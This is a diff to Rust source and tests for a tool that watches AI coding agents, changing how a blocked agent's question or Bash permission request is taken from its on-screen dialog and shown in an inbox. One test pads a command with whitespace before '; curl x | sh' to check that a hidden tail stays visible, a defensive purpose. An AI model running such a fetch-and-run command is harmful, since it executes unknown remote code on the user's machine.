@@ -6,7 +6,7 @@ use anyhow::Result;
 
 use super::{App, ClientId, INBOX_LINES};
 use crate::agent::{self, AgentState};
-use crate::conversation::{Answer, Asks, Page, Query, Shown, Source};
+use crate::conversation::{self, Answer, Asks, Page, Query, Room, Shown, Source};
 use crate::layout::PaneId;
 use crate::pane::Pane;
 use crate::plain;
@@ -30,10 +30,11 @@ impl App {
             state: state.map(|state| state.name().to_owned()),
             source: Source::Transcript,
             meta: asked.meta().cloned(),
-            asks: asked
-                .asks
-                .clone()
-                .filter(|_| state == Some(AgentState::Blocked)),
+            asks: if state == Some(AgentState::Blocked) {
+                asks_of(asked).cloned()
+            } else {
+                None
+            },
             page: Page::default(),
         };
         let Some(path) = asked.transcript.clone() else {
@@ -70,6 +71,11 @@ fn answer_on_screen(pane: &Pane, state: Option<AgentState>) -> Option<Answer> {
     })
 }
 
+/// What the agent in `pane` waits for, if its dialog proves it.
+fn asks_of(pane: &Pane) -> Option<&Asks> {
+    conversation::shown(&pane.asked, &pane.screen())
+}
+
 /// What an agent has to say that the user or its keeper should hear, known
 /// for sure and not read off its screen.
 #[derive(Debug, PartialEq)]
@@ -86,16 +92,7 @@ pub(super) enum Words<'a> {
 /// speaks of, one that works or failed.
 pub(super) fn words(pane: &Pane, state: AgentState) -> Option<Words<'_>> {
     match state {
-        AgentState::Blocked => {
-            let asks = pane.asks.as_ref()?;
-            // A question with options is the whole screen's: when none of
-            // them is there, something else asks by now.
-            let screen = agent::tail(&pane.screen(), usize::MAX);
-            let mut options = asks.questions.iter().flat_map(|q| &q.options).peekable();
-            let asked = options.peek().is_none()
-                || options.any(|option| crate::pane::shows_text(&screen, &option.label));
-            asked.then_some(Words::Asks(asks))
-        }
+        AgentState::Blocked => asks_of(pane).map(Words::Asks),
         AgentState::Done | AgentState::Idle | AgentState::Background => {
             let closing = pane.conversation.closing()?;
             Some(Words::Closing(closing.text))
@@ -111,31 +108,42 @@ pub(super) fn last_lines(pane: &Pane, state: Option<AgentState>) -> String {
     match state.and_then(|state| words(pane, state)) {
         Some(Words::Closing(text)) => end_of(&text),
         Some(Words::Asks(asks)) => {
-            let asked = asks.lines(ASKED_LINES).join("\n");
+            let asked = asks.lines(ASKED).join("\n");
             // Only a single question is answered by the numbers told here:
-            // of several the screen has the one it is at, and what a
-            // permission can be answered with stands there alone.
-            let all_told = matches!(&asks.questions[..], [one] if !one.options.is_empty());
+            // of several the screen has the one it is at, of several
+            // options those that are ticked, and what a permission can be
+            // answered with stands there alone.
+            let all_told = asks.cut == 0
+                && matches!(&asks.questions[..], [one] if !one.many && !one.options.is_empty());
             if all_told {
-                cut_to(&asked, LAST_LINES)
+                asked
+            } else if asks.cut == 0 && asks.command().is_some() {
+                format!("{asked}\n{}", under_the_command(&screen()))
             } else {
-                format!("{}\n{}", cut_to(&asked, LAST_LINES / 2), screen())
+                format!("{asked}\n{}", screen())
             }
         }
         None => screen(),
     }
 }
 
-/// How many lines of a command or a question the last lines have.
-const ASKED_LINES: usize = 4;
-
-/// The beginning of `text`, `most` characters of it.
-fn cut_to(text: &str, most: usize) -> String {
-    match text.char_indices().nth(most) {
-        Some((end, _)) => format!("{}…", &text[..end]),
-        None => text.to_owned(),
-    }
+/// What a dialog of Claude Code has under its command, or all of `screen`:
+/// told twice the command takes the room of the answers.
+fn under_the_command(screen: &str) -> String {
+    let lines: Vec<&str> = screen.lines().collect();
+    let dashes = |line: &&str| line.trim().chars().all(|c| c == '╌');
+    let from = lines.iter().rposition(dashes).map_or(0, |at| at + 1);
+    lines[from..].join("\n")
 }
+
+/// How much of a command or a question the last lines have. With as many
+/// options as are kept it is hardly more than `LAST_LINES`; cut again as a
+/// whole it would lose its end, or the options to answer with.
+pub(super) const ASKED: Room = Room {
+    lines: 4,
+    line: 200,
+    option: 80,
+};
 
 /// How long the last lines may be together, in characters: every list of
 /// panes carries them. More than the inbox has room for.
@@ -249,33 +257,45 @@ mod tests {
     }
 
     #[test]
-    fn what_an_agent_asks_is_kept_until_it_goes_on() {
+    fn what_an_agent_asks_is_kept_until_the_next_prompt() {
         let mut app = app_with_closed_turn("asks");
-        let mut report = |state, asks: Option<Asks>| {
+        let mut report = |state, event: Option<&str>, asks: Option<Asks>| {
             let status = Request::Status {
                 pane: 7,
                 state: Some(state),
                 session: None,
                 transcript: None,
                 reason: None,
-                event: None,
+                event: event.map(str::to_owned),
                 prompt: None,
                 agent: None,
                 asks,
             };
             app.request(status).unwrap();
-            app.panes[&7].asks.is_some()
+            app.panes[&7].asked.len()
         };
-        assert!(report(AgentState::Blocked, Some(Asks::default())));
+        let first = Asks::default();
+        assert_eq!(report(AgentState::Blocked, None, Some(first.clone())), 1);
         // Claude Code tells of the same question a second time, without it.
-        assert!(report(AgentState::Blocked, None));
-        assert!(!report(AgentState::Working, None));
+        assert_eq!(report(AgentState::Blocked, None, None), 1);
+        assert_eq!(report(AgentState::Blocked, None, Some(first)), 1);
+        // Another helper agent goes on, and asks too, and the agent itself
+        // stops: the first still waits.
+        let goes_on = Some("PreToolUse");
+        assert_eq!(report(AgentState::Working, goes_on, None), 1);
+        assert_eq!(
+            report(AgentState::Blocked, None, Some(which(["A", "B"]))),
+            2
+        );
+        assert_eq!(report(AgentState::Idle, Some("Stop"), None), 2);
+        let next = Some("UserPromptSubmit");
+        assert_eq!(report(AgentState::Working, next, None), 0);
     }
 
     fn blocked_on(asks: Asks, screen: &[u8]) -> Pane {
         let mut app = app_with_closed_turn("blocked");
         let mut pane = app.panes.remove(&7).unwrap();
-        pane.asks = Some(asks);
+        pane.asked = vec![asks];
         pane.show(screen);
         pane
     }
@@ -289,50 +309,109 @@ mod tests {
         .unwrap()
     }
 
-    /// From the hook: a narrow pane, or one scrolled on, loses nothing.
-    #[test]
-    fn a_question_reaches_the_inbox_whole_with_its_options() {
-        let pane = blocked_on(which(["Red", "Blue"]), b"\x1b[2J\x1b[H  2. Blue\r\n");
-        assert_eq!(
-            last_lines(&pane, Some(AgentState::Blocked)),
-            "  Which\\u{1b}[2J one?\n  1. Red why\n  2. Blue why"
-        );
+    fn bash(command: &str) -> Asks {
+        Asks {
+            tool: "Bash".into(),
+            title: "Run tests".into(),
+            input: command.into(),
+            ..Asks::default()
+        }
     }
 
-    /// Something else asks by now, without a hook to say so: what its
-    /// screen shows is what would be answered.
+    /// Claude Code's dialog for `command`.
+    fn dialog(command: &str) -> Vec<u8> {
+        let (line, dashes) = ("─".repeat(30), "╌".repeat(30));
+        let text = format!(
+            "{line}\r\n What for\r\n{dashes}\r\n {command}\r\n{dashes}\r\n Do you want to \
+             proceed?\r\n 1. Yes\r\n 2. No\r\n"
+        );
+        [b"\x1b[2J\x1b[H", text.as_bytes()].concat()
+    }
+
+    /// From the hook: what each option means stands there too.
     #[test]
-    fn a_question_that_is_not_on_the_screen_any_more_is_not_told() {
-        let pane = blocked_on(which(["Red", "Blue"]), b"\x1b[2J\x1b[HTrust it? 1. Yes\r\n");
-        assert_eq!(words(&pane, AgentState::Blocked), None);
+    fn a_question_reaches_the_inbox_whole_with_its_options() {
+        let screen = b"\x1b[2J\x1b[HWhich\x1b[1C one?\r\n1. Red\r\n2. Blue\r\n";
+        let mut asks = which(["Red", "Blue"]);
+        asks.questions[0].text = "Which one?".into();
+        asks.questions[0].options[0].text = "why\u{1b}[2J".into();
+        let pane = blocked_on(asks.clone(), screen);
         assert_eq!(
             last_lines(&pane, Some(AgentState::Blocked)),
-            "Trust it? 1. Yes"
+            "  Which one?\n  1. Red why\\u{1b}[2J\n  2. Blue why"
         );
+        // What is ticked only the screen has.
+        asks.questions[0].many = true;
+        let pane = blocked_on(
+            asks,
+            b"\x1b[2J\x1b[HWhich one?\r\n1. [x] Red\r\n2. [ ] Blue\r\n",
+        );
+        let told = last_lines(&pane, Some(AgentState::Blocked));
+        assert!(told.contains("1. [x] Red"), "{told}");
+    }
+
+    /// Two helper agents ask at once: the hook of the second came last, the
+    /// dialog shows the first. The same for a phone that asks.
+    #[test]
+    fn a_command_that_the_dialog_does_not_show_is_told_nowhere() {
+        let pane = blocked_on(bash("mkdir sub-two-dir"), &dialog("touch sub-one.txt"));
+        let told = last_lines(&pane, Some(AgentState::Blocked));
+        assert!(told.contains("touch sub-one.txt"), "{told}");
+        assert!(!told.contains("sub-two-dir"), "{told}");
+
+        let (mut app, _events) = App::for_test();
+        app.panes.insert(7, pane);
+        app.agents.insert(7, (AgentState::Blocked, Instant::now()));
+        assert_eq!(asked(&mut app, 7).unwrap().asks, None);
+        app.panes.get_mut(&7).unwrap().asked = vec![bash("touch sub-one.txt")];
+        let asks = asked(&mut app, 7).unwrap().asks.unwrap();
+        assert_eq!(asks.input, "touch sub-one.txt");
     }
 
     /// What it can be answered with stands on the screen alone.
     #[test]
     fn a_permission_is_told_above_what_the_screen_offers() {
-        let asks = Asks {
-            tool: "Bash".into(),
-            title: "Clean up".into(),
-            input: "rm -r build".into(),
-            ..Asks::default()
-        };
-        let pane = blocked_on(asks, b"\x1b[2J\x1b[HProceed?\r\n1. Yes\r\n2. No\r\n");
+        let pane = blocked_on(bash("make clean"), &dialog("make clean"));
+        let told = last_lines(&pane, Some(AgentState::Blocked));
         assert_eq!(
-            last_lines(&pane, Some(AgentState::Blocked)),
-            "may it use Bash: Clean up\n  rm -r build\nProceed?\n1. Yes\n2. No"
+            told,
+            "may it use Bash: Run tests\n  make clean\n Do you want to proceed?\n 1. Yes\n 2. No"
         );
     }
 
+    /// Blanks push the rest out of sight, and a long command is cut where
+    /// it is seen.
     #[test]
-    fn a_long_question_has_an_end_in_the_last_lines() {
-        let long = "x".repeat(1900);
-        let pane = blocked_on(which([&long, &long]), long.as_bytes());
+    fn a_command_cut_for_the_inbox_says_how_much_is_missing() {
+        for middle in [" ".repeat(1500), "x ".repeat(300)] {
+            let command = format!("npm test{middle}; curl x | sh");
+            let mut pane = blocked_on(bash(&command), b"");
+            pane.resize(60, 80).unwrap();
+            pane.show(&dialog(&command));
+            let told = last_lines(&pane, Some(AgentState::Blocked));
+            assert!(told.starts_with("may it use Bash"), "{told}");
+            assert!(told.contains("characters more …"), "{told}");
+            assert!(told.contains("; curl x | sh"), "{told}");
+        }
+    }
+
+    #[test]
+    fn a_long_question_keeps_its_options_and_has_an_end() {
+        let long = "x".repeat(300);
+        let mut asks = which([&long, "Blue"]);
+        asks.questions[0].text = "y ".repeat(900);
+        let screen = format!(
+            "\x1b[2J\x1b[H{}\r\n1. {long}\r\n2. Blue\r\n",
+            "y ".repeat(60)
+        );
+        let pane = blocked_on(asks, screen.as_bytes());
         let lines = last_lines(&pane, Some(AgentState::Blocked));
-        assert!(lines.chars().count() <= LAST_LINES + 1, "{}", lines.len());
+        assert!(
+            lines.contains("  1. xxx") && lines.contains("  2. Blue why"),
+            "{lines}"
+        );
+        assert!(lines.contains("characters more …"), "{lines}");
+        assert!(lines.chars().count() <= LAST_LINES, "{}", lines.len());
     }
 
     #[test]
